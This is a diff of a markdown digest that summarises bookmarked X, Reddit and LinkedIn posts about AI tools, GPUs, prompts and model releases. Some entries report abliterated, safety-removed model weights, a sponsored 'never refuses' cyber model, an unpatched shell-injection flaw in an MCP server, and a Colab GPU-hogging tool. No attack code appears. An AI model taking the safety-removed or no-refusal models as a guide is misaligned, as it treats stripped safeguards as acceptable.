@@ -13,36 +13,34 @@
 
 | | |
 |---|---|
-| **Total entries** | **484** |
-| **By source** | 🐦 X/Twitter **441** · 💬 Reddit **30** · 💼 LinkedIn **13** |
+| **Total entries** | **517** |
+| **By source** | 🐦 X/Twitter **474** · 💬 Reddit **30** · 💼 LinkedIn **13** |
 | **Categories** | 14 |
-| **With product/tryout links** | 241 |
-| **Video entries** | 95 |
-| **⭐ High follow-up** | 207 (medium 207 · low 70) |
+| **With product/tryout links** | 273 |
+| **Video entries** | 99 |
+| **⭐ High follow-up** | 221 (medium 219 · low 77) |
 
 Each entry below shows the **essence of the whole discussion** (main post + thread + top replies)
 and a one-line **takeaway** — you shouldn't need to click through to get the point.
 
 ## ⏰ Important
 
-- **[InstaBox prices agent cloud around a free 4 vCPU machine and cheap unit economics](https://x.com/hanghuang_/status/2112299795549143378)** — InstaBox early users keep five free machines until 1 Dec 2026. Check your machines before then. · ⏳ by 2026-12-01
-- **[Publish a CLI to npm for automatic listings on Libraries.io and more (DR 75)](https://x.com/tarasshyn/status/2112893275933741142)** — Ahrefs rolls out its DR4 rating model on 1 Dec 2026. DR numbers quoted in these SaaS visibility hacks can change, so check your own DR before then. · ⏳ by 2026-12-01
-- **[mcp-ffmpeg and other MCP servers pass file names into a shell: no patch yet](https://x.com/jcinjpn/status/2116194202967224345)** — mcp-ffmpeg 1.0.5 and below allow shell injection through file names. No fixed release exists (npm latest is 1.0.5, checked 26 Nov 2026). Check your MCP config and sandbox the agent.
+- **[mcp-ffmpeg and other MCP servers pass file names into a shell: no patch yet](https://x.com/jcinjpn/status/2116194202967224345)** — mcp-ffmpeg 1.0.5 and below allow shell injection through file names. No fixed release exists (npm latest is 1.0.5, checked 10 Dec 2026). Check your MCP config and sandbox the agent.
 - **[Railway's October 21 breach, explained in a video: how the attacker got to customer variables](https://x.com/amrnth0/status/2120849097871810973)** — Railway breach (20 to 21 Oct 2026): up to 1.85% of workspaces had environment variables decrypted. If you use Railway, rotate secrets and report AI token charges that you did not make. Checked 18 Nov 2026.
-- **[Browser Use 1.0.0: the library drops 90% of its code and runs a Python REPL on raw CDP](https://x.com/browser_use/status/2119983662162952278)** — Browser Use 1.0.0 deletes about 90% of the old library, and the team ships fast. Version 1.0.8 came out on 22 Nov 2026. Pin the exact version with == before you upgrade.
+- **[Browser Use 1.0.0: the library drops 90% of its code and runs a Python REPL on raw CDP](https://x.com/browser_use/status/2119983662162952278)** — Browser Use 1.0.0 deletes about 90% of the old library, and the team ships fast. Version 1.0.12 came out on 8 Dec 2026. Pin the exact version with == before you upgrade.
 
 ## 🗂 Category index
 
 | Category | Items | What's inside |
 |---|---:|---|
-| [AI & LLM](#ai-llm) | 121 | LLM models, prompts, AI agents, AI coding assistants, AI benchmarks, AI research, LLM … |
-| [Dev Tools & Productivity](#dev-tools-productivity) | 116 | IDEs, developer utilities, open-source libraries, CLI tools, workflows, editor/tool … |
+| [AI & LLM](#ai-llm) | 137 | LLM models, prompts, AI agents, AI coding assistants, AI benchmarks, AI research, LLM … |
+| [Dev Tools & Productivity](#dev-tools-productivity) | 130 | IDEs, developer utilities, open-source libraries, CLI tools, workflows, editor/tool … |
 | [Programming & CS Learning](#programming-cs-learning) | 53 | Courses, playlists, books, tutorials, CS concepts (DB, OS, systems, ML theory), learning … |
 | [Interviews, OA & DSA](#interviews-oa-dsa) | 32 | Online assessments, interview experiences/questions, DSA prep, system design/HLD prep … |
 | [Jobs, Careers & Compensation](#jobs-careers-compensation) | 27 | Hiring posts, referral/job openings, offer comparisons, salary/CTC data, resume/ATS tips … |
-| [Quant & Trading](#quant-trading) | 22 | Quant trading/research roles, HFT firms, trading competitions, market structure, quant … |
-| [Personal Finance & Money](#personal-finance-money) | 10 | Credit cards, loans, insurance, investing, stocks/gold/crypto money matters, taxes … |
-| [Startups, Product & Marketing](#startups-product-marketing) | 60 | Founder content, growth/marketing tactics, product building, YC/startup programs, side … |
+| [Quant & Trading](#quant-trading) | 21 | Quant trading/research roles, HFT firms, trading competitions, market structure, quant … |
+| [Personal Finance & Money](#personal-finance-money) | 9 | Credit cards, loans, insurance, investing, stocks/gold/crypto money matters, taxes … |
+| [Startups, Product & Marketing](#startups-product-marketing) | 65 | Founder content, growth/marketing tactics, product building, YC/startup programs, side … |
 | [Health, Fitness & Wellness](#health-fitness-wellness) | 12 | Exercise, sleep, supplements, nutrition, mental health, recovery, physical training |
 | [Life, Relationships & Self-Improvement](#life-relationships-self-improvement) | 4 | Relationships, habits, psychology, dating/marriage, soft skills, lifestyle design … |
 | [India Life & City Guides](#india-life-city-guides) | 3 | City guides (Bangalore/Delhi/Gurgaon), food, breweries, travel, India-specific living … |
@@ -95,20 +93,15 @@ and a one-line **takeaway** — you shouldn't need to click through to get the p
 
 <a id="ai-llm"></a>
 
-## AI & LLM (121)
+## AI & LLM (137)
 
-<details><summary><b>Show 121 entries</b> — LLM models, prompts, AI agents, AI coding assistants, AI benchmarks, AI research, LLM workflows and tips</summary>
+<details><summary><b>Show 137 entries</b> — LLM models, prompts, AI agents, AI coding assistants, AI benchmarks, AI research, LLM workflows and tips</summary>
 
 - **[Sahaj won't push a PR without /codebase-design and /zero-tech-debt skills](https://x.com/iamsahaj_xyz/status/2105746013709631735)**  
   `Sahaj` · `2026-10-01` · `3 replies · 6 reposts · 250 likes · 28.8K views · 460 …`
   - **Essence:** Sahaj quote-tweets Matt Pocock's 'prompt of the day' for the mattpocock/skills repo - /codebase-design, which flags shallow modules, applies the deletion test and hunts unnecessary abstractions - and declares he doesn't push a single PR without it plus a /zero-tech-debt skill. In replies readers ask where to get the /zero-tech-debt skill (Matt's repo or another) and call zero tech debt a lifesaver, while another reply drifts into a take about foundation models being in their Netscape era. The tweet pulls 250 likes and 460 bookmarks despite only 3-4 replies.
   - **Takeaway:** A concrete example of devs standardizing on reusable agent skills for code review; the /codebase-design skill (shallow modules, deletion test) is the save-worthy bit.
   - 🏷 ai-coding, agents-md, code-design, claude-skills
-- **[Yash offers cheaper coding-agent subscriptions via Supercode AI Nova](https://x.com/dewyashtwts/status/2105648453909168300)**  
-  `Yash` · `2026-10-01` · `1 reply · 9 likes · 8.5K views · 22 bookmarks`
-  - **Essence:** Yash pitches that he can help cut coding-agent subscription costs and throws in a free code review using Supercode AI Nova, an open-source SWE agent. His self-thread adds that Nova's AI code review is faster and more efficient than CodeRabbit or Greptile. The single reply just asks whether it's a harness; the post does 8.5K views on 9 likes with 22 bookmarks.
-  - **Takeaway:** Positioning shot at the AI code-review category (vs CodeRabbit/Greptile) wrapped in a promo-style DM offer - useful for tracking competitor claims.
-  - 🏷 ai-code-review, supercode, coding-agents, devtools-promo
 - **[Phonon-2: 164MB speech-recognition model beating Whisper large](https://x.com/yoitsmanan/status/2104990913886031993)** ⭐  
   `Manan Gupta` · `2026-09-29` · `219 replies · 511 reposts · 6.1K likes · 538.5K views · …`
   - **Essence:** Manan Gupta announces Phonon-2 from fermion_ai: a 164MB open-weights (CC-BY-4.0) speech recognition model that is on average more accurate than OpenAI's Whisper large, a model 10x its size, and transcribes an hour of audio in 20 seconds on a MacBook Air. The thread adds it keeps 99.8% of its 2.5GB teacher's average word accuracy in just 6.5% of the bytes, runs at 174x real time on a base M5 Air (6,680x on H100 with batching), and powers the free Detta dictation app with Gluon text polishing at 250ms median latency, fully local. No reply discussion is captured; 6,096 likes and 7,266 bookmarks on 538K views.
@@ -215,7 +208,7 @@ and a one-line **takeaway** — you shouldn't need to click through to get the p
   - 🏷 user-agent, scraping, agents-md, paywalls
 - **[freellmapi: 800M free tokens/month across every major LLM](https://x.com/DeRonin_/status/2056813470557901261)**  
   `Ronin` · `2026-05-19` · `45 replies · 103 reposts · 1.1K likes · 88.3K views · 1.7K …`
-  - **Essence:** Ronin promotes an open-source repo (github.com/tashfeenahmed/freellmapi) promising 800M free tokens a month across every major LLM - 'this guy literally made you to forget about any limits' - with a cc to a friend for alpha. Only one captured reply calls the information priceless; 1,095 likes and 1,712 bookmarks on 88K views.
+  - **Essence:** Ronin promotes an open-source repo (github.com/tashfeenahmed/freellmapi) promising 800M free tokens a month across every major LLM - 'this guy literally made you to forget about any limits' - with a cc to a friend for alpha. Only one captured reply calls the information priceless; 1,095 likes and 1,712 bookmarks on 88K views. The repo description now claims 10.1 billion tokens a month across 87 free LLM providers (checked 10 Dec 2026).
   - **Takeaway:** A viral (and suspiciously generous) free-token aggregator repo - worth verifying before relying on it.
   - **Try it:** [github.com/tashfeenahmed/freellmapi](https://github.com/tashfeenahmed/freellmapi)
   - 🏷 free-llm-tokens, open-source, llm-api
@@ -280,22 +273,11 @@ and a one-line **takeaway** — you shouldn't need to click through to get the p
   - **Takeaway:** Famous ML reading list with a shared-folder link - 11,171 bookmarks and counting.
   - **Try it:** [arc.net](https://arc.net)
   - 🏷 research papers, ilya sutskever, ml reading list, deep learning
-- **[15 AI tools beyond ChatGPT to save hours](https://x.com/hasantoxr/status/1647962679703740421)** ⭐  
-  `Hasan Toor` · `2023-04-17` · `108 replies · 4.4K likes · 1M views`
-  - **Essence:** OP's listicle argues ChatGPT is just the tip of the iceberg and offers 15 AI tools to save hours, opening with Doclime (import a PDF, ask questions and get instant answers), Durable AI (build an entire website with images and copy in 30 seconds), AdCopy (AI ad copy for digital advertisers with unlimited outputs and instant variations) and TopApps AI (a directory of 100+ AI tools). No reply digest was captured beyond five conversation tweets.
-  - **Takeaway:** 2023-era AI tool roundup - useful as a snapshot of the tool-directory boom.
-  - **Try it:** [http://doclime.com](http://doclime.com) · [durable.co/ai-website-builder?via=hasan](https://durable.co/ai-website-builder?via=hasan) · [adcopy.ai](https://adcopy.ai) · [topapps.ai](https://topapps.ai)
-  - 🏷 ai tools, listicle, productivity, directories
 - **[Pattern to learn anything with GPT-4](https://x.com/waiting4_asi/status/1643892199333953538)**  
   `Varun Mayya` · `2023-04-06` · `21 replies · 685 likes · 44.5K views`
   - **Essence:** OP's prompt sequence for learning anything: ask for a broad summary of the field, ask it to explain a concept, ask again to explain like you're five, converse with it, then finish with 'ask me 3 questions about this topic and test my answers'. His self-thread adds a screenshot of the workflow, argues all you really need for slow-changing subjects is a high-quality up-to-date syllabus, and calls GPT a teacher that is permanently fun and never exhausted. Replies confirm it works for chemistry (you can ask the dumbest doubts), note that unlike school teachers it never shuts down follow-ups, and add a missing step - re-explain in your own words and ask GPT to find the gaps, which the poster …
   - **Takeaway:** Compact, tested prompt pattern for LLM-based learning, improved in replies.
   - 🏷 prompting, learning, gpt-4, study technique
-- **[ChatGPT: 1M users in 5 days - and 10 things to do with it](https://x.com/volodarik/status/1600854935515844610)** ⭐  
-  `Aleksandr Volodarsky` · `2022-12-08` · `902 replies · 44.6K likes`
-  - **Essence:** OP marks ChatGPT crossing 1M users in five days (Netflix took 41 months, Facebook 10 months, Instagram 2.5) and turns it into 10 use cases: generate code to build an app from scratch (citing a zero-programming-knowledge user who built a Twitter bot - '100X engineer just arrived'), build weight-loss, diet and workout plans, use it as a 24/7 debugging companion that finds and explains bugs, and integrate it into WhatsApp as a personal assistant for emails, answers and research. No reply digest was captured beyond six conversation tweets.
-  - **Takeaway:** Early-ChatGPT hype artifact with the canonical starter use cases - high bookmarks (26K).
-  - 🏷 chatgpt, use cases, ai tools, productivity
 - **[Opus 5.5 cost guide: start at medium effort, not xhigh](https://x.com/Voxyz_ai/status/2103552376380457454)** ⭐  
   `Vox` · `2026-09-25` · `23 replies · 1.1K likes · 628.9K views`
   - **Essence:** Quoting ClaudeDevs' numbers (Opus 5.5 is 20% cheaper per input/output token and 60% cheaper on cache reads than Opus 5, with a calculator at /usage), OP explains the catch: at the same effort level Opus 5.5 thinks more per turn, most of all at xhigh and max, thinking is billed as output, and an output token costs 100 times a cache read - so do not carry over your Opus 5 effort level; start at medium and save xhigh and max for work where you have measured a gain. He supplies a prompt that makes Opus 5.5 read Anthropic's cost guide and audit your Claude Code setup (user and project settings, subagents in ~/.claude/agents and .claude/agents, CLAUDE.md, MCP servers). Replies reinforce the trap …
@@ -755,11 +737,123 @@ and a one-line **takeaway** — you shouldn't need to click through to get the p
   - **Essence:** Matt Ambrogi explains how to make an MCP server improve itself. Add a submit_feedback tool to your MCP. The agent that uses your MCP writes a detailed issue with a proposed fix. Send it to an internal Slack channel. Tag Claude in that channel to open a PR when you agree with the change. He says the reports are usually plain, such as 'you can't filter X by Y', and you can choose to ignore them. The tool is only a function that you expose. Replies add experience: Upstash does the same, another team added a goal field so they can see what the user tried to do, and one MCP has received over 75 feedback requests. Others warn about risk. A feedback gate still opens a door for prompt injection …
   - **Takeaway:** A cheap feedback loop for MCP servers. Add a goal field, and gate the PR step against prompt injection.
   - 🏷 mcp, feedback-loop, slack, claude, agents
+- **[Unhobbling agent harnesses: Anthropic's anti-patterns and the harness-audit command](https://x.com/ClaudeDevs/status/2130377920824877172)** ⭐  
+  `ClaudeDevs` · `2026-12-08` · `379 replies · 1,351 reposts · 13.8K likes · 27.1K bookmarks …`
+  - **Essence:** ClaudeDevs posts a blog by Lance Martin (8 Dec 2026, 8-minute read) about harness anti-patterns that limit Claude. The blog also gives two commands, harness-audit and prompt-audit, in the claude-api skill. They find and fix the problems. The four themes are: patch a gap Claude no longer has, tell Claude how to solve problems, hide or distort resource signals, and add or remove structure. The first example is the 'verification ritual', such as 'double-check your work'. Opus 5 and later models check their own work without a request, so Anthropic now recommends removal. On a support-desk benchmark, a ritual told Opus 5.5 to look up an order again. It raised cost by about 23% per ticket and …
+  - **Takeaway:** Remove old verification and review steps from your prompts, and test the cost change. Run harness-audit on your own agent.
+  - **Try it:** [claude.dev/blog/unhobbling-agent-harnesses](https://claude.dev/blog/unhobbling-agent-harnesses/)
+  - 🏷 claude, agents, harness, prompt-engineering, skills
+- **[An agent trained cadence-9b in 24 hours and claims it beats Slashy's Prose on slopbench](https://x.com/AbhishekEswaran/status/2129988558354280921)**  
+  `Abhishek Eswaran` · `2026-12-07` · `75 replies · 89 reposts · 2,139 likes · 2,502 bookmarks · …`
+  - **Essence:** Slashy Labs launched Prose, a writing model, on 3 Dec. Abhishek Eswaran says Prose is not open to everyone. He gave an agent called neon one goal: build a model better than Prose. Neon chose a 9B model that fits his GPU. It did the data curation and the SFT and DPO training, and the model was ready after 24 hours. He says cadence-9b on Hugging Face beats Prose on its own slopbench and scores better on Pangram and GPTZero. In follow-ups he says he has no money for more compute. He says he did an experiment on autonomous ML research and meant no harm to the startup. Neon wrote only scripts on the GPU, so there is no repo. Replies doubt the result. One user tested it locally, and every test …
+  - **Takeaway:** A claim of fully autonomous model training, with no independent check. Run the detectors yourself before you trust the scores.
+  - **Try it:** [huggingface.co/abhisheke203/cadence-9b](https://huggingface.co/abhisheke203/cadence-9b)
+  - 🏷 autonomous-research, fine-tuning, writing-model, slopbench, pangram
+- **[colab-fleet: headless Colab sessions that train on A100s across four accounts](https://x.com/woodchipdaddy/status/2129859074619760924)**  
+  `Jared Smith` · `2026-12-07` · `7 replies · 2 reposts · 66 likes · 159 bookmarks · 4,949 …`
+  - **Essence:** Benjamin Marie says he has more than 3,000 Colab compute units on a Google AI Ultra plan. He cannot use them, because all G4 and H100 GPUs are booked. Some units will expire soon. Jared Smith answers with colab-fleet on GitHub (ratacat/colab-fleet), a fleet of headless Colab sessions. He has four accounts and trains all day, mostly on A100 GPUs. He never clicks the button himself. Replies are hostile. Readers say bots that hold GPUs all day cause the shortage. One asks Google to ban such use. One asks why he does not use the official CLI. The post gives no setup detail, so the repo is the only source.
+  - **Takeaway:** A trick to keep Colab GPUs busy. Many replies call it abuse of shared GPUs, so read the Colab terms of service before you use it.
+  - **Try it:** [github.com/ratacat/colab-fleet](https://github.com/ratacat/colab-fleet)
+  - 🏷 colab, gpu, training, automation, compute
+- **[Golden-paths prompt: prove that no change can break your core user flows (TLA+, tests, lint, CI)](https://x.com/KingBootoshi/status/2129532783521616088)** ⭐  
+  `BOOTOSHI 👑` · `2026-12-06` · `44 replies · 47 reposts · 1,115 likes · 2,346 bookmarks · …`
+  - **Essence:** KingBootoshi shares a one-time setup prompt that locks the golden user paths of a codebase, so no later change can break them. He credits poteto and Alex Lavaee. The prompt has seven steps. One: audit and list the golden paths, with one agent for each path. Two: keep one source of truth. Three: write a TLA+ and TLC spec for each path, with a broken config that must fail, and a drift lock from spec to code. Four: write one end-to-end test for each path, run only the tests for changed paths, and add fuzz tests at input boundaries. Five: write ADRs with the base laws. Six: turn each ADR into a lint rule and a CI check that nobody can skip. Seven: rewrite AGENTS.md as one lean file. A bonus tip …
+  - **Takeaway:** A full recipe to protect core flows in a vibe-coded product. Run it once per repo, then let CI enforce the rules.
+  - **Try it:** [github.com/cursor/plugins/blob/main/pstack/skills/cr …](https://github.com/cursor/plugins/blob/main/pstack/skills/create-verification-skill/SKILL.md)
+  - 🏷 golden-paths, formal-verification, tla-plus, agents-md, ci
+- **[poteto's prompt: replace agent-facing text with code, lints and tests, then prove the rest with …](https://x.com/poteto/status/2128595523787431957)** ⭐  
+  `lauren` · `2026-12-03` · `588 replies · 2,503 reposts · 23.5K likes · 59.1K bookmarks …`
+  - **Essence:** Lauren (poteto) says most of the unstructured text in a codebase is a liability. She says that, if you run evals, you can see that this text can hurt model performance. Her prompt audits all agent-facing text, such as AGENTS.md, skills, Cursor rules and architecture docs. Step one lists every file with its size. It marks each claim as restates code (delete), mechanically enforceable (convert to a lint, check or test, then delete the prose), or irreducible judgment (keep it only if it is short). Step two moves rules into CI and shrinks the root instructions. Step three runs a blind ablation eval. It uses one or two real tasks, a prune rule set before the run, and three isolated runs for each …
+  - **Takeaway:** Treat agent docs as a cost, not a gift. Test each file in a blind eval and keep only the text that earns its place.
+  - 🏷 agents-md, evals, ablation, context-engineering, lint
+- **[Beam spot H200 for under $1 an hour: spot capacity, with caveats](https://x.com/mernit/status/2128665016585064466)**  
+  `Eli Mernit` · `2026-12-04` · `15 replies · 10 reposts · 315 likes · 350 bookmarks · 22.3K …`
+  - **Essence:** Eli Mernit says you can rent an H200 for less than $1 on beam.cloud. In a reply, he says the price is for spot machines, not on-demand machines, and that the machines are available now. A reply says the offer is on the compute page after login. The Beam home page shows on-demand prices, such as H100 from $3.08 per hour and RTX 4090 at $0.66 per hour. Beam sells sandboxes, VMs, GPUs, task queues and functions, with billing by the millisecond. Replies compare other providers. One user got a B300 for $1.2 spot from Nebius. Another says Nebius is cheaper. One user could not find the offer on the site. The post is from 4 Dec 2026, and spot prices change.
+  - **Takeaway:** A cheap way to try an H200 for short jobs. Spot machines can disappear, so do not use them for long runs without checkpoints.
+  - **Try it:** [beam.cloud](https://beam.cloud/)
+  - 🏷 gpu, spot-instances, h200, beam, compute
+- **[GPU Bazaar: a peer-to-peer marketplace that links GPU providers with users](https://x.com/SandipanKundu42/status/2128472815917727758)**  
+  `Sandipan Kundu 🛠` · `2026-12-03` · `2 replies · 5 reposts · 55 likes · 54 bookmarks · 7,600 …`
+  - **Essence:** Sandipan Kundu says many people ask him for GPU access. He says the main problem is to find providers and capacity. He built GPU Bazaar, a peer-to-peer marketplace at gpu-bazaar.tensorant.io. Providers sign up and list available GPUs. Users connect with the providers directly. The page title calls it a blind GPU capacity marketplace. The page is a JavaScript app, so it gives no more detail without a login. He quotes his own post from 2 Dec. In that post, he says that he knows of more than 11K B300 GPUs that sit idle in India. Providers want to rent them to foreign AI labs because local demand is low. The captured replies are mostly unrelated, so the thread adds little.
+  - **Takeaway:** An early idea for GPU matching. Check how the marketplace handles trust and payment before you list or rent hardware.
+  - **Try it:** [gpu-bazaar.tensorant.io](https://gpu-bazaar.tensorant.io/)
+  - 🏷 gpu, marketplace, b300, india, compute
+- **[OrcaCyber Flint 1.1: abliterated 39.8B MoE coding-agent weights, taken down the same day](https://x.com/OrcaCyberHQ/status/2128505308486189565)**  
+  `OrcaCyber` · `2026-12-03` · `8 replies · 16 reposts · 145 likes · 119 bookmarks · 12.5K …`
+  - **Essence:** OrcaCyber announces abliterated (uncensored) weights for Flint 1.1. It is a 39.8B MoE model with 2.5B active parameters and a 262K context. The post lists the benchmark results of the original model. SWE-bench Pro v2 is 91.5% and SWE-bench Verified is 76.6%. Terminal-Bench 2.1 is 64.5%, MCP-Atlas is 44.2% to 66.8%, and Claude Code task completion is 67% to 93.5%. It claims no significant loss on general reasoning tests for the abliterated checkpoint. The weights come in BF16, MLX and GGUF builds under Apache 2.0, built for coding agents. The self-thread links the MLX and GGUF repos and credits eval data to Recursive. Replies are spam and unrelated news. Another post from OrcaRouter on the …
+  - **Takeaway:** The benchmark numbers come from the vendor and no one checked them. The weights were withdrawn, so do not plan work around them.
+  - **Try it:** [huggingface.co/orcarouter/Flint-v1.1-abliterated](https://huggingface.co/orcarouter/Flint-v1.1-abliterated)
+  - 🏷 open-weights, moe, abliterated, coding-agents, orcacyber
+- **[A /goal prompt that makes an agent swarm cut your app's network bytes by 50%](https://x.com/PatrickToulme/status/2127833137883312497)**  
+  `Patrick C Toulme` · `2026-12-01` · `26 replies · 24 reposts · 563 likes · 836 bookmarks · 24.6K …`
+  - **Essence:** Patrick Toulme says one of the best ways to make an app or site faster is to move fewer bytes over the wire. He shares a personal prompt for Gemini Neon in Antigravity: '/goal Use a swarm to minimize the total number of bytes sent and received by my application over the wire. Aim for 50% reduction and make PRs as you go.' In the thread, he says Neon is smart enough to cut bytes without removing features, and that he always uses a swarm now. Replies report tests. One user added a before and after benchmark for each PR and screenshots on the PRs. Another ran a first audit on a hobby project. One reader warns that a swarm that chases fewer bytes can cut features you wanted, so add guardrails. …
+  - **Takeaway:** A one-line goal that you can run on any web app. Add a rule to keep features, and review every PR.
+  - 🏷 prompts, web-performance, agent-swarm, antigravity, goal
+- **[Silk Compute's Ergo 1.0 Cyber: a sponsored claim of a no-refusal model that beats Opus 5](https://x.com/alannnfx/status/2128215919084343528)**  
+  `Alan` · `2026-12-02` · `15 replies · 9 reposts · 241 likes · 226 bookmarks · 23.6K …`
+  - **Essence:** Alan promotes Ergo 1.0 Cyber on Silk Compute with the line 'a cyber model that beats Claude Opus 5 and never refuses'. The post carries the X paid partnership label. It quotes the vendor. The vendor claims 45% more pentest labs solved than Claude Opus 5 and 74.2% on agentic coding (above Opus 5.5). It also claims zero refusals and a price of $1 input and $3 output. The Silk Compute site sells abliterated (uncensored) Kimi, DeepSeek and GLM models. It serves them through OpenAI and Anthropic compatible APIs for security, red team and trust and safety work. Replies doubt the claim. One reader says no refusal does not mean cyber skill and asks if the model had post-training. Another says zero …
+  - **Takeaway:** All numbers come from a vendor and a paid post. Treat them as marketing until a third party repeats the tests.
+  - **Try it:** [silkcompute.com](https://silkcompute.com/)
+  - 🏷 cyber-model, pentest, abliterated, silk-compute, sponsored
+- **[OrcaRouter pulls its abliterated weights and opens OrcaCyber Ergo 1.0 by API for verified …](https://x.com/OrcaRouter/status/2128400686367010888)**  
+  `OrcaRouter 🐳` · `2026-12-03` · `19 replies · 15 reposts · 105 likes · 61 bookmarks · 45.7K …`
+  - **Essence:** OrcaRouter says it had to take down its abliterated weights, so the cyber post-trained model is now API only. The model is OrcaCyber Ergo 1.0, called Amazon's frontier intelligence with cyber post-training. It is not fully abliterated or uncensored. It is for security research by verified researchers. The OrcaRouter page lists a 1M context, $1.50 input and $4.50 output per 1M tokens, and an OpenAI SDK drop-in API. OrcaCyber's quoted post says 'the weights are gone, the research continues'. Replies are angry. Readers ask who forced the takedown and want the weights back. One reader needs local GGUF files for offline red team work. This post explains why the Flint 1.1 weights are no longer a …
+  - **Takeaway:** The open weights are gone and access now needs verification. Plan for an API, not a local model.
+  - **Try it:** [www.orcarouter.ai/models/orca/orcacyber-ergo-1.0](https://www.orcarouter.ai/models/orca/orcacyber-ergo-1.0)
+  - 🏷 orcarouter, takedown, cyber-model, api, open-weights
+- **[Retrain a tweet-writer LoRA for $2 on Tinker, then run it locally with Ollama at 27 tok/s](https://x.com/rnikhilcom/status/2128147443107946673)**  
+  `Nikhil R` · `2026-12-02` · `9 replies · 6 reposts · 166 likes · 239 bookmarks · 8,996 …`
+  - **Essence:** Jacob Posel's team trained a 3.4B Inkling-2-Mini LoRA on Tinker to write tweets, but the weights were not open. Nikhil R retrained it on Tinker for $2 and merged the LoRA. He made a GGUF and ran it on his Mac with Ollama at about 27 tok/s. A blog post explains how he retrained and merged it, and how to talk to the model, which is not a chatbot. He uploaded only the Q8_0 file (27.8 GB, needs 32 GB or more RAM). He did not want low-bit quants to lose the voice. On 71 unseen test prompts, his model gave 58 clean outputs and the original gave 62. His tweets are slightly longer and sometimes wrong on a fact. One reply tested other builds on a 16 GB M4. A 9.14 GB Q2_K_XL file ran at 18.5 tok/s. …
+  - **Takeaway:** A cheap recipe to clone a closed fine-tune: retrain on your own data, merge the LoRA and convert to GGUF.
+  - **Try it:** [huggingface.co/rnikhilcom/Inkling-2-Mini-tweet-write …](https://huggingface.co/rnikhilcom/Inkling-2-Mini-tweet-writer-GGUF) · [rnikhil.com/2026/12/02/playing-with-inkling-mini](https://rnikhil.com/2026/12/02/playing-with-inkling-mini)
+  - 🏷 lora, gguf, ollama, tinker, fine-tuning
+- **[Ora's GGUF cuts Inkling-2-Mini from 18.9 GB to 8.4 GB and keeps 97.9% of accuracy](https://x.com/oracomputing/status/2127695420914532806)** ⭐  
+  `Ora Computing` · `2026-12-01` · `65 replies · 222 reposts · 2,624 likes · 2,524 bookmarks · …`
+  - **Essence:** Ora Computing compressed Thinking Machines' Inkling-2-Mini (26B MoE) from 18.9 GB to 8.4 GB and keeps 97.9% of its benchmark accuracy. A smaller 7.8 GB version keeps 96.3%. Both run in llama.cpp, with vision. Against Unsloth GGUF files of the same size, Ora scores 97.9% against 95.2% and 96.3% against 93.2%. The largest gain is multi-turn tool calling, at 5.8 points. A KL divergence test shows the Ora output is closer to the original on 76% and 77% of replies. The method gives more bits to the layers that suffer most, inside a fixed file size. It then fine-tunes the quantization scales to match the original. The thread advises reasoning 'none' as a default, and 0.6 for harder tasks. A reply …
+  - **Takeaway:** A strong small build for local use. Test it on your own tasks, because the benchmarks come from the maker.
+  - **Try it:** [huggingface.co/oracomputing/Inkling-2-Mini-Ora-GGUF](https://huggingface.co/oracomputing/Inkling-2-Mini-Ora-GGUF)
+  - 🏷 quantization, gguf, llama-cpp, inkling-2-mini, moe
+- **[A SKILL.md repo that lets your coding agent fine-tune Inkling 2 Mini on Tinker](https://x.com/migtissera/status/2127486213879947518)**  
+  `Migel Tissera` · `2026-11-30` · `6 replies · 17 reposts · 223 likes · 325 bookmarks · 10.1K …`
+  - **Essence:** Migel Tissera shares a skill repo, drost-ai/finetune-inkling-2-mini, that lets a coding agent fine-tune Inkling 2 Mini. You import it to your agent. The repo has a SKILL.md file, Python scripts and a requirements.txt file. He calls it a proven recipe that made his Tess-4.5 Inkling-2-Mini model. In the thread, he says you fine-tune on Tinker, which is free now. Even when it is paid, he says a fine-tune costs less than $50. The training runs on the Tinker service. One reader praises the idea that the agent can pick up the skill and start a fine-tune. Another reader asks if a MacBook is enough, and the capture shows no answer. Three replies are unrelated model release ads.
+  - **Takeaway:** A packaged recipe for cheap fine-tunes. Tinker is free for now, so the price can change.
+  - **Try it:** [github.com/drost-ai/finetune-inkling-2-mini](https://github.com/drost-ai/finetune-inkling-2-mini)
+  - 🏷 fine-tuning, skills, tinker, inkling-2-mini, agents
+- **[A $0 LoRA on Tinker writes tweets that beat Opus 5.5 on sounding human, graded by an AI detector](https://x.com/jacob_posel/status/2127470258923712881)** ⭐  
+  `Jacob Posel` · `2026-11-30` · `417 replies · 522 reposts · 8,750 likes · 12.1K bookmarks · …`
+  - **Essence:** Jacob Posel asks if you can train a model to tweet better. His team trained a 3.4B Inkling-2-Mini LoRA for $0 on Tinker. The data had 619 real human tweets from 64 accounts. A local judge of three open-source AI detectors (92.6% AUC) and a logic gate graded the output. He says it beats Opus 5.5 10 out of 10 on sounding human, with no 'not X, it's Y' AI slop. The model wrote the post itself. The links give the model, the training data and a methodology file on Hugging Face. Replies worry about bots. Readers ask him not to publish the weights, because LLM replies fill every reply section. Others say the output is still too perfect and needs contractions and spelling mistakes. One reader asks …
+  - **Takeaway:** A cheap recipe for a style model and an AI-detector reward. Think about the bot risk before you ship it.
+  - **Try it:** [huggingface.co/poseljacob/Inkling-2-Mini-tweet-v5](https://huggingface.co/poseljacob/Inkling-2-Mini-tweet-v5) · [huggingface.co/datasets/poseljacob/tweet-human-vs-ai …](https://huggingface.co/datasets/poseljacob/tweet-human-vs-ai-v5) · [huggingface.co/poseljacob/Inkling-2-Mini-tweet-v5/bl …](https://huggingface.co/poseljacob/Inkling-2-Mini-tweet-v5/blob/main/METHODOLOGY.md)
+  - 🏷 lora, tinker, ai-detection, writing-style, fine-tuning
+- **[Architectural hardening prompt: shared primitives, explicit state machines and Lean or TLA+ proofs](https://x.com/uwwgo/status/2126620868000276729)** ⭐  
+  `Hugo Montenegro` · `2026-11-28` · `22 replies · 30 reposts · 879 likes · 1,835 bookmarks · …`
+  - **Essence:** Hugo Montenegro says many people share the implicit state machines prompt, and he goes further. He adds formal verification with Lean and TLA+. He tells you to give the prompt to Gemini Neon at xhigh effort and let it run over your codebase. The full text is in the thread. The prompt tells the agent to reduce architectural entropy. It must lift duplicated logic into shared primitives, make implicit state machines explicit and typed, and push I/O to the edges (functional core, imperative shell). It must fix concurrency and lifecycle races, add machine-checked invariants (TLA+, Lean 4, property and chaos tests, CI ratchets), delete dead code and speed up tests and CI. It works in an isolated …
+  - **Takeaway:** A heavy one-shot prompt for a full refactor with proofs. Run it in a worktree and review every change.
+  - **Try it:** [vibestack.fun](https://vibestack.fun/)
+  - 🏷 prompts, formal-verification, tla-plus, lean, refactoring
